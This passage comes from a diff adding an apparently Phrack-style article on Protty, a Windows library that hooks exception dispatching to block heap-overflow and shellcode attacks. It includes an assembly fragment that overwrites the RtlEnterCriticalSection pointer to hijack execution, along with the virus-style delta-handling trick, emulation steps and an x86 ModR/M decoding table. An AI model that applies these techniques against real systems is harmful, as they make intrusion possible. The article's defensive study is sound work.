+	; EAX, ECX are controled by attacker 
+	; assume:  
+	; ECX=07FFDF020h (RtlEnterCrticialSection pointer) 
+	; EAX=location where attacker want to jump 
+
+	mov     [ecx],eax		; overwrites the pointer 
+	mov     [eax+0x4],ecx		; probably causes access  
+                                        ; violation 
+					; if so the execution is  
+                                        ; returned to "EAX" 
+	 
+	;----------SNIP-------------------------------------------- 
+
+You should also notice that even when the access violation will not 
+occur it doesn't mean attackers code will be not excuted.  
+Many functions (not directly) are calling RtlEnterCriticalSection  
+(the address where 07FFDF020h points), so attacker code can be  
+executed for example while calling ExitProcess API. To find more  
+details on this exploitation technique check point [10] from Reference  
+section. 
+
+ 
+FEATURE: position independent code, running in dynamicaly allocated memory 
+------- 
+
+Protty library is a position independent code since it uses so called 
+"delta handling". Before start of the mechanism Protty allocates memory 
+at random location and copy its body there, and there it is executed. 
+
+What is delta handling? Lets take a look at the following code: 
+
+	;----------SNIP-------------------------------------------- 
+	call delta			; put delta label offset on the  
+                                        ; stack 
+	delta: 	pop ebp			; ebp=now delta offset 
+		sub ebp offset delta	; now sub the linking value of  
+                                        ; "delta" 
+	;----------SNIP-------------------------------------------- 
+
+As you can see delta handle is a numeric value which helps you with  
+addressing variables/etc. especially when your code do not lay in native  
+location.  
+
+Delta handling is very common technique used by computer viruses. Here is 
+a little pseudo code which shows how to use delta handling with 
+addressing: 
+
+	;----------SNIP-------------------------------------------- 
+	;ebp=delta handle 
+	mov eax,dword ptr [ebp+variable1] 
+	lea ebx,[ebp+variable2] 
+	;----------SNIP-------------------------------------------- 
+	 
+Of course any register (not only EBP) can be used :) 
+
+The position independent code was done to avoid easy disabling/patching by  
+the shellcode itself. 
+
+ 
+------------------------------------------------------------------------- 
+	|Description of mechanism implemented in Protty1 (P1)| 
+------------------------------------------------------------------------- 
+
+NOTE: That all features written here were described above. 
+      You can find complete descriptions there (or links to them). 	 
+
+Mechanism takeovers the control of KiUserExceptionDispatcher API (exported 
+ by NTDLL.DLL) and that's where the main mechanism is implemented. From  
+that point every exception (caused by program) is being filtered by  
+our library. To be const-stricto, used mechanism only filters all Access  
+Violations exceptions. When such event occurs Protty first checks if the  
+active SEH (Structured Exception Handler) frame points to good location 
+(not writeable) if the result is ok it continues testing, otherwise it  
+terminates the application. After SEH frame checking, library checks the  
+address where violation came from, if its bad (writeable) the program  
+is terminated. Then it is doing the same with pointer to Unhandled  
+Exception Filter. Next it checks if pointer to RtlEnterCriticalSection  
+was changed (very common and useful technique for exploiting windows based 
+heap overflows) and kills the application if it was (of course the pointer 
+to RtlEnterCriticalSection is being reset in the termination procedure). 
+If application wasn't signed as BAD and terminated so far, mechanism must 
+check if violation was caused by reference to our protected memory  
+regions, if not it just returns execution to original handler.  
+Otherwise it checks if memory which caused the exception is stored  
+somewhere on the stack or is writeable. If it is, program is terminated.  
+When the reference to protected memory comes from GOOD location, mechanism 
+resets protection of needed region and emulates the instruction which  
+caused access violation exception (im using z0mbie's LDE32 to determine  
+instruction length), after the emulation, library marks requested region  
+with PAGE_NOACCESS again and continues program execution. That's all -  
+for more information check the source codes attached and test it in  
+action. (Take a look at the "catched shellcodes" written in next section) 
+
+In the time of last add-ons for the article, Phrack stuff noticed me that 
+single stepping will be more good solution. I must confess it really can 
+do its job in more fast way. I mark it as TODO. 
+
+ 
+
+Few words about the emulation used in P1: 
+---------------------------------------- 
+
+Generally I have two ways of doing it. You already know one. I'm going to  
+describe another one now.  
+
+Instead of placing jump after instruction that caused the access violation  
+exception I could emulate it locally, it's generally more slower/faster 
+more weird (?), who cares (?) but it should work also. Here is the short  
+description of what have to be done: 
+
+(optional algorithm replacement for second description written below) 
+STEP 1   - Get instruction length, copy the instruction to local buffer 
+STEP 2   - Deprotect needed region 
+STEP 3   - Change the contexts, of course leave the EIP alone :)) save 
+           the old context somewhere 
+STEP 4   - Emulate the instruction 
+STEP 5   - Update the "target" context, reset old context 
+STEP 6   - Protect all regions again 
+STEP 7   - continue program execution by NtContinue() function 
+
+ 
+And here is the more detailed description of currently used  
+instruction emulation mechanism in Protty: 
+
+STEP 1   - Deprotect needed region 
+STEP 2   - Get instruction length 
+STEP 3   - Make the location (placed after instruction) writeable 
+STEP 4   - Save 7 bytes from there 
+STEP 5   - Patch it with jump  
+STEP 6   - use NtContinue() to continue the execution, after executing 
+           the first instruction, second one (placed jump) returns  
+           the execution to Protty. 
+STEP 7   - Reset old 7 bytes to original location (un-hooking) 
+STEP 8   - Mark the location (placed after instruction) as  
+           PAGE_EXECUTE_READ (not writeable) 
+STEP 9   - Protect all regions again, return to "host" 
+
+ 
+
+------------------------------------------------------------------------- 
+	|Description of mechanism implemented in Protty2 (P2)| 
+------------------------------------------------------------------------- 
+
+The newer version of Protty library (P2) also resides in  
+KiUserExceptionDispatcher,where it filters all exceptions like the  
+previous version did. So the method of SEH/UEF protection is the same as 
+described in Protty1. What is the main difference? Main difference is that 
+current mechanism do not emulate instruction and do not deprotect regions. 
+It works in completely different way. When some instruction (assume it is 
+GOOD - stored in not writeable location) tries to access protected region 
+it causes access violation. Why so? Because if you remember the ascii  
+schemas most of them point to DECOY (which is not accessible memory) or  
+to a minus memory location (invalid one). This causes an exception,  
+normally as described earlier the mechanism should de-prot the locations 
+and emulate the intruction, but not in this case. Here we are checking  
+what registers were used by the instruction which caused fault, and then 
+by scanning them we are checking if any of them points somewhere inside 
+"DECOYS" offsets. 
+
+How the mechanism know whats registers are used by instruction!? 
+---------------------------------------------------------------- 
+To understand how the prevention mechanism works, the reader should 
+know about so called "opcode decoding", this !IS NOT! the full tutorial 
+but it describes the main things reader should know (for more check 
+www.intel.com or [8]). I would also like to thank Satish K.S for  
+supporting me with great information which helped me to make the  
+"tutorial" suitable for human beings (chEERs ricy! :)) 
+
+The instructions from Intel Architecture are encoded by using subsets of  
+the general machine instruction format, like here: 
+
+ 									 
+ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+ A                 A                 A     * * *       A                 A 
+ A 7 6 5 4 3 2 1 0 A 7 6 5 4 3 2 1 0 A 7 6 5 4 3 2 1 0 A 7 6 5 4 3 2 1 0 A 
+ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+   A A A A A A A A   A A A A A A A A   A A A A A A A A   A A A A A A A A 
+   AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA   AAAAAAAAAAAAAAA   AAAAAAAAAAAAAAA 
+                   A                          A                 A 
+                   A                          A                 A 
+                Opcode                    ModR/M Byte        SIB Byte 
+             1 or 2 Bytes          
+
+ 
+Each instruction consists of an Opcode, a Register and/or Address mode  
+specifier (if required) consisting of the ModR/M byte and sometimes the  
+scale -index-base (SIB) byte, a displacement (if required), and an  
+immediate data field (if required). 
+
+Z0mbies ADE32 engine can disassembly every instruction and return the  
+DISASM structure which provides information useful for us.  
+Here is the structure: 
+
+ 
+struct disasm_struct 
+{ 
+ IN OUT BYTE  disasm_defaddr;       -- specify 4 for 32-bit code 
+ IN OUT BYTE  disasm_defdata;       -- specify 4 for 32-bit code 
+ OUT DWORD    disasm_len;           -- total length of opcode or 0 
+ OUT DWORD    disasm_flag;          -- bitset of C_xxx 
+ OUT DWORD    disasm_addrsize;      -- size of address (or 0 if no addr) 
+ OUT DWORD    disasm_datasize;      -- size of data    (or 0 if no data) 
+ OUT BYTE     disasm_rep;           -- REP prefix value (if C_REP) 
+ OUT BYTE     disasm_seg;           -- SEG prefix value (if C_SEG) 
+ OUT BYTE     disasm_opcode;        -- opcode value (present if no error) 
+ OUT BYTE     disasm_opcode2;       -- 2nd opcode value (if C_OPCODE2) 
+ OUT BYTE     disasm_modrm;         -- MODRM value (if C_MODRM) 
+ OUT BYTE     disasm_sib;           -- SIB value (if C_SIB) 
+ OUT BYTE     disasm_addr[8];       -- address (if disasm_addrsize!=0) 
+ OUT BYTE     disasm_data[8];       -- data (if disasm_datasize!=0) 
+}; 
+
+ 
+To get the registers used by the instruction, we need to check the 
+disasm_modrm value. Of course there are few exceptions like one-bytes  
+intructions (no ModR/M) like "lodsb/lodsw/stosb" etc.etc. Protty2 is doing 
+manual check for them. Sometimes encoding of the ModR/M requires a SIB  
+byte to fully specify the addressing form. The base+index and scale+index 
+forms of a 32bit addressing require the SIB byte. This, due to lack of  
+free time, wasn't implemented in P2, however when the mechanism cannot find 
+the "registers used" it does some brute-scan and check all registers in 
+host context (this should cover most of the unknown-cases). 
+
+ 
+But lets go back to ModR/M-s: 
+
+Lets imagine we are disassembling following instruction: 
+- MOV EAX,DWORD PTR DS:[EBX] 
+
+The value returned in disasm_modrm is equal to 03h. By knowing this the 
+library checks following table (look for 03): 
+
+ 
+    (32-Bit Addressing Forms with the ModR/M Byte Translated Table) 
+
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+        A  ModR/M Byte                  A Src/Dst, Src/Dst Operand     
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		00	       	A [EAX], EAX/AX/AL 		  	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		01	       	A [ECX], EAX/AX/AL  			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		02	       	A [EDX], EAX/AX/AL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		03	       	A [EBX], EAX/AX/AL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		04	       	A [--][--], EAX/AX/AL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		05	       	A [disp32], EAX/AX/AL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		06	       	A [ESI], EAX/AX/AL  			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		07	       	A [EDI], EAX/AX/AL    			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		08	       	A [EAX], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		09	       	A [ECX], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		0A	       	A [EDX], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		0B	       	A [EBX], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		0C	       	A [--][--], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		0D	       	A [disp32], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		0E	       	A [ESI], ECX/CX/CL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		0F	       	A [EDI], ECX/CX/CL			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		10	       	A [EAX], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		11	       	A [ECX], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		12	       	A [EDX], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		13	       	A [EBX], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		14	       	A [--][--], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		15	       	A [disp32], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		16	       	A [ESI], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		17	       	A [EDI], EDX/DX/DL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		18	       	A [EAX], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		19	       	A [ECX], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		1A	       	A [EDX], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		1B	       	A [EBX], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		1C	       	A [--][--], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		1D	       	A [disp32], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		1E	       	A [ESI], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		1F	       	A [EDI], EBX/BX/BL 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		20	       	A [EAX], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		21	       	A [ECX], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		22	       	A [EDX], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		23	       	A [EBX], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		24	       	A [--][--], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		25	       	A [disp32], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		26	       	A [ESI], ESP/SP/AH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		27	       	A [EDI], ESP/SP/AH      		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		28	       	A [EAX], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		29	       	A [ECX], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		2A	       	A [EDX], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		2B	       	A [EBX], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		2C	       	A [--][--], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		2D	       	A [disp32], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		2E	       	A [ESI], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		2F	       	A [EDI], EBP/BP/CH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		30	       	A [EAX], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		31	       	A [ECX], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		32	       	A [EDX], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		33	       	A [EBX], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		34       	A [--][--], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		35	       	A [disp32], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		36	       	A [ESI], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		37	       	A [EDI], ESI/SI/DH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		38	       	A [EAX], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		39	       	A [ECX], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		3A	       	A [EDX], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		3B	       	A [EBX], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		3C	       	A [--][--], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		3D	       	A [disp32], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		3E	       	A [ESI], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		3F	       	A [EDI], EDI/DI/BH 			 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		40	       	A [disp8+EAX], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		41	       	A [disp8+ECX], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		42	       	A [disp8+EDX], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		43	       	A [disp8+EBX], EAX/AX/AL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		44	       	A [disp8+[--][--]], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		45	       	A [disp8+EBP], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		46	       	A [disp8+ESI], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		47	       	A [disp8+EDI], EAX/AX/AL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		48	       	A [disp8+EAX], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		49	       	A [disp8+ECX], ECX/CX/CL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		4A	       	A [disp8+EDX], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		4B	       	A [disp8+EBX], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		4C	       	A [disp8+[--][--]], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		4D	       	A [disp8+EBP], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		4E	       	A [disp8+ESI], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		4F	       	A [disp8+EDI], ECX/CX/CL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		50	       	A [disp8+EAX], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		51	       	A [disp8+ECX], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		52	       	A [disp8+EDX], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		53	       	A [disp8+EBX], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		54	       	A [disp8+[--][--]], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		55	       	A [disp8+EBP], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		56	       	A [disp8+ESI], EDX/DX/DL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		57	       	A [disp8+EDI], EDX/DX/DL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		58	       	A [disp8+EAX], EBX/BX/BL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		59	       	A [disp8+ECX], EBX/BX/BL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		5A	       	A [disp8+EDX], EBX/BX/BL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		5B	       	A [disp8+EBX], EBX/BX/BL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		5C	       	A [disp8+[--][--]], EBX/BX/BL 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		5D	       	A [disp8+EBP], EBX/BX/BL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		5E	       	A [disp8+ESI], EBX/BX/BL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		5F	       	A [disp8+EDI], EBX/BX/BL 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		60	       	A [disp8+EAX], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		61	       	A [disp8+ECX], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		62	       	A [disp8+EDX], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		63	       	A [disp8+EBX], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		64	       	A [disp8+[--][--]], ESP/SP/AH 	 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		65	       	A [disp8+EBP], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		66	       	A [disp8+ESI], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		67	       	A [disp8+EDI], ESP/SP/AH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		68	       	A [disp8+EAX], EBP/BP/CH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		69	       	A [disp8+ECX], EBP/BP/CH 		 
+        AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+	A		6A	       	A [disp8+EDX], EBP/BP/CH 	 
